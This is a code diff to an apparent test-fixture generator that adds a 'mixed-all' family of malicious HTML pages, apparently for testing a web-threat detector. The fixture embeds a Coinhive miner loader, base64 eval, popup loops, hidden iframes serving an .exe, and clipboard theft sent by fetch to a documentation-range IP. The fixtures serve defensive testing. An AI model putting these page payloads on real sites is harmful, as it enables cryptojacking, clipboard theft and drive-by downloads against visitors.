@@ -117,6 +117,29 @@ def malicious(family: str, index: int) -> str:
               <iframe src="http://203.0.113.{10 + n}/fixture" width="1" height="1"></iframe>
             </div>""",
         )
+    if family == "mixed-all":
+        return page(
+            f"Mixed-all fixture {n}",
+            f"""<script src="https://coinhive.com/lib/coinhive.min.js"></script>
+            <script>
+              const miner = 'new CoinHive.Anonymous miner.start';
+              eval(atob('Y29uc29sZS5sb2coJ21peGVkLWFsbCB7bn0nKQ=='));
+              document.write(unescape('%3Cspan%3Eready%3C/span%3E'));
+              for (let index = 0; index < {5 + n}; index += 1) {{
+                try {{ window.open('about:blank', '_blank'); }} catch (error) {{}}
+              }}
+              try {{
+                navigator.clipboard.readText()
+                  .then((text) => fetch('http://203.0.113.{20 + n}/leak?d=' + encodeURIComponent(text || 'none')))
+                  .catch(() => fetch('http://203.0.113.{20 + n}/leak?d=none'));
+              }} catch (error) {{}}
+              try {{ new WebSocket('ws://203.0.113.{40 + n}/socket'); }} catch (error) {{}}
+            </script>
+            <div style="display:none">
+              <iframe src="/setup-{n}.exe" width="1" height="1"></iframe>
+              <iframe src="http://203.0.113.{60 + n}/fixture" width="1" height="1"></iframe>
+            </div>""",
+        )
     if family == "mixed":
         return page(
             f"Mixed fixture {n}",
@@ -163,6 +186,7 @@ def main() -> None:
         "auto-meta",
         "hidden-raw",
         "mixed",
+        "mixed-all",
         "popup",
         "eval-hidden",
     ]
